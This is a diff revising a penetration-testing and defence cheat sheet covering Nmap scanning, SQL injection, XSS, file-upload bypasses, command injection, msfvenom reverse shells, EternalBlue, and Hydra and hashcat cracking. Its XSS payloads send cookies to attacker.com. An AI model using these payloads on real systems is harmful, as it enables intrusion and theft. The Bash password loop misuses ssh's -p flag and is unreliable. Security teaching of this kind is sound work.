 ```
-Configure mandatory access controls.
+The state of the two systems that confine a program to what it needs.
 
-**File Permissions**
+**Permissions of key files**
 ```bash
 chmod 600 ~/.ssh/authorized_keys
 chmod 700 ~/.ssh
 chmod 644 /etc/passwd
 chmod 000 /etc/shadow
 ```
-Enforce proper file permissions.
+Permissions for the SSH folder and for the files that hold the accounts.
 
-### Threat Detection
+### Signs of an attack
 
-**SSH Brute Force Detection**
+**Failed SSH logins**
 ```bash
 grep "Failed password" /var/log/auth.log | grep sshd | wc -l
 grep "Invalid user" /var/log/auth.log | tail -10
 ```
-Identify failed SSH authentication attempts.
+How many there were, and which names were tried.
 
-**Privilege Escalation Detection**
+**Use of sudo**
 ```bash
 grep "sudo" /var/log/auth.log
 auditctl -w /etc/sudoers -p wa -k sudoers_modifications
 ```
-Monitor for privilege escalation attempts.
+Who used sudo, and a rule that records any change to its settings.
 
-**Malware Detection**
+**Viruses with ClamAV**
 ```bash
-clamav /home/
 freshclam
+clamscan -r /home/
 clamscan -r /
 ```
-Scan for known malware signatures.
+Updates the signatures, then scans a folder or the whole disk.
 
-**Network Anomalies**
+**Traffic**
 ```bash
 tcpdump -i eth0 -c 100
 tshark -i eth0
 suricata -c /etc/suricata/suricata.yaml -i eth0
 ```
-Capture and analyze suspicious network traffic.
+A short capture, or the alerts of Suricata.
 
 ## Linux, purple team
 
-### Threat Hunting
+### Threat hunting
 
-**Hunt for Suspicious Processes**
+**Processes that look wrong**
 ```bash
 ps auxww | grep -E "(nc|bash|python|perl|ruby)"
 lsof -p PID -n
 strace -p PID
 ```
-Identify suspicious process execution.
+Shells and interpreters that are open, then the files and system calls of one process.
 
-**Hunt for Persistence**
+**Persistence**
 ```bash
 find /etc/cron.* -type f
 cat ~/.bashrc ~/.profile
 find / -name ".ssh" -type d 2>/dev/null
 ```
-Search for persistence mechanisms.
+Scheduled jobs, start-up files of the shell and folders of SSH keys.
 
-**Hunt for Data Exfiltration**
+**Data that leaves**
 ```bash
 grep -r "nc\|curl\|wget" /home
 find / -mtime -1 -size +100M 2>/dev/null
 ```
-Identify data exfiltration attempts.
+Transfer tools named in home folders, and large files made in the last day.
 
 ## Network
 
-### Host Discovery
+### Finding hosts
 
-**Ping Sweep**
+**Ping sweep**
 ```bash
 for i in {1..254}; do ping -c 1 192.168.1.$i > /dev/null && echo "192.168.1.$i is up" & done
 fping -a -g 192.168.1.0/24
 ```
-Discover live hosts on network segment.
+Pings each address of the network in turn.
 
-**Nmap Host Discovery**
+**Hosts with Nmap**
 ```bash
 nmap -sn 192.168.1.0/24
 nmap -sn --exclude 192.168.1.1 192.168.1.0/24
 nmap -sn -iL targets.txt
 ```
-Fast host discovery without port scanning.
+Finds the hosts that are up and leaves their ports alone.
 
-**ARP Scan**
+**Hosts with ARP**
 ```bash
 arp-scan -l
 arp-scan -I eth0 192.168.1.0/24
 ```
-Discover hosts via ARP on local network.
+Finds the hosts of the local network, including those that do not answer a ping.
 
-### Port Scanning
+### Finding ports and services
 
-**Nmap Full Scan**
+**Everything about a host**
 ```bash
 nmap -A -sV -p- -T4 192.168.1.100
 nmap -A -sV -p- -T4 -O 192.168.1.100 -oX scan.xml
 ```
 Ports, services and operating system in one scan.
 
-**Nmap Service Detection**
+**Services and versions**
 ```bash
 nmap -sV 192.168.1.100
 nmap -sV --version-intensity 9 192.168.1.100
 ```
-Identify services and versions.
+The program behind each open port, and its version.
 
-**Nmap OS Detection**
+**Operating system**
 ```bash
 nmap -O 192.168.1.100
 nmap -O --osscan-guess 192.168.1.100
 ```
-Operating system fingerprinting.
+A guess at the system from the way it answers.
 
-**Nmap UDP Scan**
+**UDP ports**
 ```bash
 nmap -sU 192.168.1.100
 nmap -sU -p 53,123,161 192.168.1.100
 ```
-Scan UDP services.
+The UDP ports. It is slow, so name the ones you need.
 
-**Nmap NSE Scripts**
+**Nmap scripts**
 ```bash
 nmap -sC 192.168.1.100
 nmap --script=smb-os-discovery 192.168.1.100
 nmap --script=http-robots.txt 192.168.1.100
 ```
-Run NSE scripts for additional information.
+The default scripts, or one by name.
 
-### DNS & Network Enumeration
+### DNS and Netcat
 
-**Zone Transfer**
+**Zone transfer**
 ```bash
 dig @ns1.example.com example.com AXFR
 nslookup -type=axfr example.com ns1.example.com
 ```
-Attempt DNS zone transfer for domain reconnaissance.
+Asks a name server for its whole zone.
 
-**DNS Reverse Lookup**
+**Name of an address**
 ```bash
 dig -x 192.168.1.100
 nslookup 192.168.1.100
@@ -1067,69 +1067,69 @@ host 192.168.1.100
 ```
 Find hostnames from IP addresses.
 
-**Netcat Port Scan**
+**Ports with Netcat**
 ```bash
 nc -zv -w 2 192.168.1.100 1-1000
 for port in 22 80 443 3306 5432; do nc -zv -w 2 192.168.1.100 $port; done
 ```
-Port scanning with netcat.
+Tries a range of ports, or a short list of them.
 
-### Traffic Analysis
+### Reading traffic
 
-**Packet Capture**
+**Capture**
 ```bash
 tcpdump -i eth0 -w capture.pcap
 tcpdump -i eth0 -n host 192.168.1.100
 tcpdump -i eth0 -n "tcp port 80 or tcp port 443"
 ```
-Capture network traffic for analysis.
+Writes the traffic to a file, or shows that of one host or of the web.
 
-**Wireshark Analysis**
+**Wireshark**
 ```bash
 wireshark -i eth0
 wireshark -r capture.pcap
 tshark -r capture.pcap -T fields -e ip.src -e tcp.dstport
 ```
-Analyze captured packets.
+Opens an interface or a file. TShark prints chosen fields from it.
 
 ## Web applications
 
-### SQL Injection
+### SQL injection
 
-**Basic SQL Injection**
+**A login form**
 ```sql
 ' OR '1'='1' -- -
 ' OR 1=1 -- -
 admin' --
 ' OR '1'='1
 ```
-Bypass authentication using SQL injection.
+A condition that is always true, put where the name goes.
 
-**Union-Based SQLi**
+**UNION**
 ```sql
 ' UNION SELECT version(),database(),user() -- -
 ' UNION SELECT @@version,@@datadir,user() -- -
 ' UNION SELECT NULL,table_name FROM information_schema.tables -- -
 ```
-Extract database information via UNION queries.
+Adds a second question to the first, and its answer appears in the page.
 
-**Time-Based Blind SQLi**
+**By delay**
 ```sql
 ' AND SLEEP(5) -- -
 ' AND (SELECT * FROM (SELECT(SLEEP(5)))a) -- -
 ' OR SLEEP(5) -- -
 ```
-Extract data through response time analysis.
+The page says nothing, so a wait of five seconds is the answer.
 
-**Boolean-Based Blind SQLi**
+**True or false**
 ```sql
 ' AND 1=1 -- -
 ' AND 1=2 -- -
 ' AND SUBSTRING(version(),1,1)='5' -- -
 ```
-Extract data through true/false responses.
+The page changes with the answer, one character at a time.
 
-### Cross-Site Scripting (XSS)
+### Cross-site scripting (XSS)
 
 **Reflected XSS**
 ```html
@@ -1137,16 +1137,16 @@ Extract data through true/false responses.
 \"><img src=x onerror=alert('XSS')>
 \"><svg onload=alert('XSS')>
 ```
-JavaScript injection into page output.
+A script in the address or in a form, which the page repeats.
 
 **Stored XSS**
 ```html
 <script>fetch('http://attacker.com/log?cookie='+document.cookie)</script>
 <img src=x onerror="fetch('http://attacker.com/'+btoa(JSON.stringify(document.cookie)))">
 ```
-Persistent JavaScript execution.
+A script that the site keeps and shows to everyone who opens the page.
 
-**DOM-Based XSS**
+**DOM XSS**
 ```javascript
 <script>
 var url = new URL(window.location);
@@ -1154,11 +1154,11 @@ var param = url.searchParams.get('search');
 document.write(param);
 </script>
 ```
-DOM manipulation vulnerabilities.
+A page that writes part of its own address without cleaning it.
 
-### File Upload Exploitation
+### File uploads
 
-**Executable Upload**
+**A file that runs**
 ```bash
 shell.php
 shell.php5
@@ -1167,59 +1167,59 @@ shell.asp
 shell.aspx
 shell.jsp
 ```
-Upload executable files for code execution.
+Endings that a web server may run in place of showing.
 
-**Bypass Techniques**
+**Around a filter**
 ```bash
 shell.php.jpg
 shell.jpg.php
 shell.php%00.jpg
 shell.php::$DATA
 ```
-Bypass file extension filters.
+Names that a weak check of the ending lets through.
 
-### Path Traversal
+### Path traversal
 
-**Directory Traversal**
+**Path traversal**
 ```
 ../../../../etc/passwd
 ../../windows/win.ini
 ...\/...\/...\/windows/system32/drivers/etc/hosts
 ....//....//....//etc/passwd
 ```
-Access files outside intended web root.
+A path that climbs out of the folder of the site.
 
-### Command Injection
+### Command injection
 
-**OS Command Injection**
+**Command injection**
 ```bash
 ; whoami ;
 | cat /etc/passwd
 `id`
 $(whoami)
 ```
-Execute arbitrary OS commands.
+A second command after the first, where a site passes text to the shell.
 
 ## Exploitation
 
-### Metasploit Framework
+### Metasploit
 
-**Start MSF Console**
+**Opening Metasploit**
 ```bash
 msfconsole
 msfconsole -r exploit.rc
 ```
-Launch Metasploit exploitation framework.
+Opens the console, or runs the commands of a file.
 
-**Payload Generation**
+**Making a payload**
 ```bash
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f exe -o shell.exe
 msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f elf -o shell.elf
 msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -o shell.php
 ```
-Generate encoded payloads.
+A program that connects back, for Windows, for Linux or for PHP.
 
-**Exploit Usage**
+**Running an exploit**
 ```
 use exploit/windows/smb/ms17_010_eternalblue
 set RHOST 192.168.1.100
@@ -1227,9 +1227,9 @@ set PAYLOAD windows/meterpreter/reverse_tcp
 set LHOST 192.168.1.100
 exploit
 ```
-Execute exploits.
+Choose the module, set the target and your own address, then run it.
 
-### Hash Cracking
+### Cracking hashes
 
 **John the Ripper**
 ```bash
@@ -1238,7 +1238,7 @@ john --wordlist=rockyou.txt hashes.txt
 john --rules hashes.txt
 john --format=NT hashes.txt
 ```
-CPU-based password hash cracking.
+Tests a word list against a file of hashes on the processor.
 
 **Hashcat**
 ```bash
@@ -1246,78 +1246,78 @@ hashcat -m 1000 -a 0 hashes.txt rockyou.txt
 hashcat -m 1800 -a 0 shadow.txt wordlist.txt
 hashcat -m 5500 -a 0 ntds.dit wordlist.txt
 ```
-GPU-accelerated hash cracking.
+Does the same on the graphics card. The number after `-m` is the kind of hash.
 
-### Brute Force Attacks
+### Guessing passwords
 
-**Hydra Brute Force**
+**Hydra**
 ```bash
 hydra -l admin -P rockyou.txt -f 192.168.1.100 http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect"
 hydra -L users.txt -P passes.txt 192.168.1.100 ssh
 hydra -l root -P wordlist.txt 192.168.1.100 ftp
 ```
-Parallel password brute force tool.
+Tries names and passwords against a login over the network. It is loud, and it locks accounts.
 
-**Custom Brute Force**
+**A loop in Bash**
 ```bash
 for pass in $(cat wordlist.txt); do ssh user@target -p $pass 2>/dev/null && echo "Found: $pass"; done
 ```
-Custom brute force script.
+The same idea in one line of Bash.
 
 ## Defence
 
-### Intrusion Detection Systems
+### Intrusion detection
 
-**Snort IDS**
+**Snort**
 ```bash
 snort -c /etc/snort/snort.conf -i eth0 -A full
 snort -c /etc/snort/snort.conf -r capture.pcap
 ```
-Monitor network traffic for intrusion signatures.
+Compares traffic with rules, from an interface or from a file.
 
-**Suricata IDS**
+**Suricata**
 ```bash
 suricata -c /etc/suricata/suricata.yaml -i eth0
 suricata -r capture.pcap -c /etc/suricata/suricata.yaml
 ```
 Watch the traffic with Suricata rules.
 
-### Host Security
+### Files and logs of a host
 
-**File Integrity Monitoring**
+**Files that changed**
 ```bash
 aide --init
 aide --check
 tripwire --init
 tripwire --check
 ```
-Monitor system files for unauthorized modifications.
+The first command of each tool makes the record, and the second compares with it.
 
-**Log Analysis**
+**Logs**
 ```bash
 grep "Failed" /var/log/auth.log
 auditctl -l
 tail -f /var/log/secure
 ```
-Analyze system and security logs.
+Failed logins, the audit rules in force and the login log of Red Hat.
 
-### Network Security
+### Firewall and traffic
 
-**Firewall Management**
+**Firewall rules**
 ```bash
 ufw status
 iptables -L -n
 firewall-cmd --list-all
 ```
-Configure and monitor firewall rules.
+The rules in force, from three firewalls.
 
-**Network Monitoring**
+**Traffic**
 ```bash
 tcpdump -i eth0 -w traffic.pcap
 zeek -r capture.pcap
-netflow-analyzer
+nfdump -R /flows/ -s ip/bytes -n 20
 ```
-Monitor network for anomalies and attacks.
+A capture to a file, the logs that Zeek writes from one, and the addresses that moved the most data.
 
 ## Before you use them
 
